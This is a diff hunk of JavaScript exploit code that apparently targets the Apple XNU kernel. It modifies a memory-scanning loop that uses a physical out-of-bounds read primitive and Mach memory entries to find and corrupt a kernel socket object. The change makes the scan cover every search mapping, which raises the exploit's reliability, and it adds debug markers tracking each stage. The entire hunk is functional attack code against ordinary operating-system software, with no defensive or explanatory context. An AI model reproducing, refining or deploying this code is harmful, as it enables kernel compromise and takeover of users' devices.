@@ -1409,33 +1409,37 @@
       uwrite64(_marker_surface + 0x3F20n, socket_ports_count);
       uwrite64(_marker_surface + 0x3F08n, 0x5352434800000000n); // "SRCH\0\0\0\0"
       let success = false;
-      // No loop — just try first search_mapping (s=0)
-      let search_mapping_address = search_mappings[0n];
-      uwrite64(_marker_surface + 0x3F08n, 0x4d4d450000000000n); // "MME\0\0\0\0\0"
-      let memory_object = new_bigint();
-      let memory_object_size = BigInt(search_mapping_size);
-      kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(memory_object_size), search_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
-      uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n); // "MLK\0\0\0\0\0"
-      surface_mlock(search_mapping_address, search_mapping_size);
-      uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n); // "SCN\0\0\0\0\0"
-      let seeking_offset = 0n;
-      let iter_count = 0n;
-      let max_iters = 8188n; // skip last 4 pages (VFS race hangs at boundary)
-      while (seeking_offset < search_mapping_size && iter_count < max_iters) {
-        uwrite64(_marker_surface + 0x3F30n, iter_count); // iteration counter
-        kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-        uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
-        uwrite64(_marker_surface + 0x3F40n, 0x4641433000000000n); // "FAC0" — before find
-        let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-        uwrite64(_marker_surface + 0x3F40n, 0x4641433100000000n); // "FAC1" — after find
-        uwrite64(_marker_surface + 0x3F68n, fac_result);
-        if (fac_result == 0n) {
-          success = true;
+      for (let s = 0n; s < n_of_search_mappings; s++) {
+        let search_mapping_address = search_mappings[s];
+        uwrite64(_marker_surface + 0x3F08n, 0x4d4d450000000000n + (s << 40n)); // "MME<s>\0\0"
+        let memory_object = new_bigint();
+        let memory_object_size = BigInt(search_mapping_size);
+        kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(memory_object_size), search_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+        uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
+        surface_mlock(search_mapping_address, search_mapping_size);
+        uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
+        let seeking_offset = 0n;
+        let iter_count = 0n;
+        let max_iters = 8188n;
+        while (seeking_offset < search_mapping_size && iter_count < max_iters) {
+          uwrite64(_marker_surface + 0x3F30n, iter_count);
+          kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
+          uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
+          uwrite64(_marker_surface + 0x3F40n, 0x4641433000000000n); // "FAC0"
+          let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
+          uwrite64(_marker_surface + 0x3F40n, 0x4641433100000000n); // "FAC1"
+          uwrite64(_marker_surface + 0x3F68n, fac_result);
+          if (fac_result == 0n) {
+            success = true;
+            break;
+          }
+          seeking_offset += PAGE_SIZE;
+          iter_count += 1n;
+          usleep(1n);
+        }
+        if (success) {
           break;
         }
-        seeking_offset += PAGE_SIZE;
-        iter_count += 1n;
-        usleep(1n); // give system time to recover between races
       }
       uwrite64(_marker_surface + 0x3F08n, 0x524c534500000000n); // "RLSE\0\0\0\0"
       // Skip sockets_release — mach_port_deallocate can hang after VFS race
